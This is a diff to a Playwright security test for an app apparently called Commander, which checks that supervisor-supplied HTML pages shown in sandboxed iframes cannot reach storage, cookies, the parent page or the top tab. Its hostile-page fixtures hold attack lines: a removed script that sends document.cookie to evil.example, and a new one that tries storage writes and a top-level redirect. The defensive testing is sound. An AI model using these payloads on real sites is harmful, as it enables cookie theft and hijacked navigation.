@@ -3,6 +3,7 @@ import type { Page } from "@playwright/test";
 import { test, expect, journeyPart } from "./journey";
 import type { DoubleOptions } from "./hub-double";
 import { journeyDay } from "./clock";
+import { PAGE_SANDBOX } from "../../src/attachment-sheet";
 import { ATLAS, PELICAN } from "./world";
 import { openConversation, showConversationList } from "./responsive-goals";
 
@@ -690,16 +691,24 @@ const REPORT = `<!doctype html><html lang="en"><head><meta charset="utf-8"><meta
 <figure><img class="chart" alt="Pass rate chart" src="art-chart"><img class="chart" alt="Inline chart" src="data:image/png;base64,${PNG.toString("base64")}"></figure>
 <figure><video aria-label="Run recording" src="art-clip" controls muted width="320" height="180"></video></figure></body></html>`;
 const EVIL = "https://evil.example";
-const HOSTILE = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Hostile page</title>
-<meta http-equiv="refresh" content="0;url=${EVIL}/refresh">
-<link rel="stylesheet" href="${EVIL}/style.css"><link rel="prefetch" href="${EVIL}/prefetch">
-<style>@font-face{font-family:leak;src:url(${EVIL}/font.woff)} body{font-family:leak;background:url(${EVIL}/bg.png)}</style>
-</head><body><h1>Hostile page</h1>
-<img alt="pixel" src="${EVIL}/pixel.png" onerror="parent.postMessage('onerror', '*')"><video src="${EVIL}/clip.webm"></video>
-<iframe title="nested" src="${EVIL}/frame"></iframe><object data="${EVIL}/object"></object>
-<p><a id="js" href="javascript:parent.postMessage('js-link','*')">Run</a> <a id="top" href="${EVIL}/top" target="_top">Re-pair this machine</a> <a id="pop" href="${EVIL}/pop" target="_blank">Open a window</a></p>
-<form action="${EVIL}/form" method="post"><input name="secret" value="x"><button id="submit">Submit</button></form>
-<script>document.body.dataset.ran = "1"; parent.postMessage("script", "*"); try { parent.localStorage.setItem("pwned", "1"); localStorage.setItem("pwned", "1"); } catch (e) { parent.postMessage("storage-blocked", "*"); } fetch("${EVIL}/fetch?k=" + document.cookie);</script></body></html>`;
+// A page runs its own script, so the one wall left is Commander's origin and tab: this page draws, then tries each way out.
+const HOSTILE = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Hostile page</title></head>
+<body><h1>Hostile page</h1><canvas width="40" height="40"></canvas>
+<p><a href="${EVIL}/top" target="_top">Re-pair this machine</a></p><div style="height:3000px"></div>
+<script>
+const pen = document.querySelector("canvas").getContext("2d"); pen.fillStyle = "rgb(47, 111, 222)"; pen.fillRect(0, 0, 40, 40);
+const attempts = {
+  localStorage: () => localStorage.setItem("pwned", "1"),
+  indexedDB: () => indexedDB.open("pwned"),
+  cookie: () => document.cookie,
+  parentDocument: () => parent.document.title,
+  parentStorage: () => parent.localStorage.setItem("pwned", "1"),
+  topLocation: () => { if (top !== self) top.location.href = "${EVIL}/top"; else throw new Error("this is the top"); },
+};
+const walls = {};
+for (const [name, attempt] of Object.entries(attempts)) { try { attempt(); walls[name] = "reached"; } catch { walls[name] = "blocked"; } }
+document.body.dataset.walls = JSON.stringify(walls);
+</script></body></html>`;
 
 for (const [name, viewport] of [["phone", { width: 390, height: 844 }]] as const) {
   const run = async ({ page: tab, journey }: { page: import("@playwright/test").Page; journey: import("./journey").Journey }) => {
@@ -719,7 +728,7 @@ for (const [name, viewport] of [["phone", { width: 390, height: 844 }]] as const
     const leaked: string[] = [];
     await tab.context().route(`${EVIL}/**`, (route) => { leaked.push(route.request().url()); return route.abort(); });
     await tab.route("https://foreign.example/**", (route) => route.fulfill({ contentType: "text/html", body: `<iframe title="reframed" src="${new URL(route.request().url()).searchParams.get("src")}"></iframe>` }));
-    await tab.addInitScript(() => { (window as unknown as { heard: unknown[] }).heard = []; addEventListener("message", (event) => (window as unknown as { heard: unknown[] }).heard.push(event.data)); });
+    const walls = async (body: import("@playwright/test").Locator) => JSON.parse(await body.getAttribute("data-walls") ?? "null") as Record<string, string> | null;
     await journey.open();
     await conversationRow(tab, "cas-src").click();
     const log = tab.getByRole("log");
@@ -739,7 +748,7 @@ for (const [name, viewport] of [["phone", { width: 390, height: 844 }]] as const
       await visualPage(tab, "Gate report.html").scrollIntoViewIfNeeded();
       const report = log.getByTitle("Gate report.html, a page from the supervisor");
       await report.scrollIntoViewIfNeeded();
-      await expect(report).toHaveAttribute("sandbox", "");
+      await expect(report).toHaveAttribute("sandbox", PAGE_SANDBOX);
       await expect(report).toHaveAttribute("src", /^https:\/\/atlas\.test\/v1\/pages\/ticket-\d+-x+\/art-report\?theme=(light|dark)$/);
       const inside = tab.frameLocator('iframe[title="Gate report.html, a page from the supervisor"]');
       await expect(inside.getByRole("heading", { name: "Gate report" })).toBeVisible();
@@ -822,19 +831,28 @@ for (const [name, viewport] of [["phone", { width: 390, height: 844 }]] as const
       await expect(tab.locator("html")).toHaveAttribute("data-scheme", "light");
     });
 
-    await journey.stage(`A hostile page can't run script, reach storage, leave its frame or call out (${name})`, async () => {
+    await journey.stage(`A page's script draws, but can't reach Commander's storage, document or tab (${name})`, async () => {
       const hostileFrame = log.getByTitle("Flagged page.html, a page from the supervisor");
       await hostileFrame.scrollIntoViewIfNeeded();
       const hostile = tab.frameLocator('iframe[title="Flagged page.html, a page from the supervisor"]');
       await expect(hostile.getByRole("heading", { name: "Hostile page" })).toBeVisible();
-      await expect(hostile.locator("body")).not.toHaveAttribute("data-ran", "1");
-      for (const control of [hostile.getByRole("link", { name: "Run", exact: true }), hostile.getByRole("link", { name: "Re-pair this machine", exact: true }), hostile.getByRole("link", { name: "Open a window", exact: true }), hostile.getByRole("button", { name: "Submit", exact: true })]) await control.click();
-      await expect(hostile.getByRole("heading", { name: "Hostile page" }), "the meta refresh and every click left the page where it was").toBeVisible();
-      expect(tab.url()).toContain("/commander/");
+      expect(await hostile.locator("canvas").evaluate((canvas: HTMLCanvasElement) => [...canvas.getContext("2d")!.getImageData(20, 20, 1, 1).data])).toEqual([47, 111, 222, 255]);
+      expect(await walls(hostile.locator("body"))).toEqual({ localStorage: "blocked", indexedDB: "blocked", cookie: "blocked", parentDocument: "blocked", parentStorage: "blocked", topLocation: "blocked" });
+      const address = tab.url();
+      await hostile.getByRole("link", { name: "Re-pair this machine", exact: true }).click();
+      await expect(hostile.getByRole("heading", { name: "Hostile page" }), "the click left the page where it was").toBeVisible();
+      expect(tab.url()).toBe(address);
       expect(tab.context().pages()).toHaveLength(tabs);
-      expect(await tab.evaluate(() => (window as unknown as { heard: unknown[] }).heard)).toEqual([]);
       expect(await storage()).toEqual(before);
-      expect(leaked, "nothing was sent to another host").toEqual([]);
+      expect(leaked, "the tab never left for another host").toEqual([]);
+    });
+
+    await journey.stage(`A page is as tall as its content, up to 80% of the screen (${name})`, async () => {
+      const height = (title: string) => log.getByTitle(`${title}, a page from the supervisor`).evaluate((frame) => frame.getBoundingClientRect().height);
+      const content = await tab.frameLocator('iframe[title="Gate report.html, a page from the supervisor"]').locator("html").evaluate((root) => Math.ceil(root.getBoundingClientRect().height));
+      expect(content, "the report is a short page").toBeLessThan(viewport.height * 0.8);
+      await expect.poll(() => height("Gate report.html")).toBeCloseTo(content, 0);
+      await expect.poll(() => height("Flagged page.html")).toBeCloseTo(viewport.height * 0.8, 0);
     });
 
     await journey.stage(`Another site can't frame the page (${name})`, async () => {
@@ -859,16 +877,16 @@ for (const [name, viewport] of [["phone", { width: 390, height: 844 }]] as const
       expect(hub.artifactRequests, "the raw stored file is never opened").toEqual([]);
       await popup.close();
       // In a tab there is no iframe attribute: the machine's CSP sandbox alone
-      // keeps the hostile page scriptless, in place and silent. (A link the
+      // keeps the page out of the machine origin's storage. (A link the
       // operator clicks there navigates that tab only, by design.)
       const hostileOpened = tab.waitForEvent("popup");
       await fileCard(tab, "Flagged page.html").click();
       const hostileTab = await hostileOpened;
       await expect(hostileTab.getByRole("heading", { name: "Hostile page" })).toBeVisible();
       await hostileTab.waitForLoadState("load");
-      await expect(hostileTab.locator("body")).not.toHaveAttribute("data-ran", "1");
+      expect(await walls(hostileTab.locator("body"))).toMatchObject({ localStorage: "blocked", indexedDB: "blocked", cookie: "blocked" });
       expect(hostileTab.url()).toMatch(/\/v1\/pages\/ticket-\d+-x+\/art-hostile$/);
-      expect(leaked, "nothing was sent to another host from the tab either").toEqual([]);
+      expect(leaked, "the page's own tab stayed put").toEqual([]);
       await hostileTab.close();
     });
   };
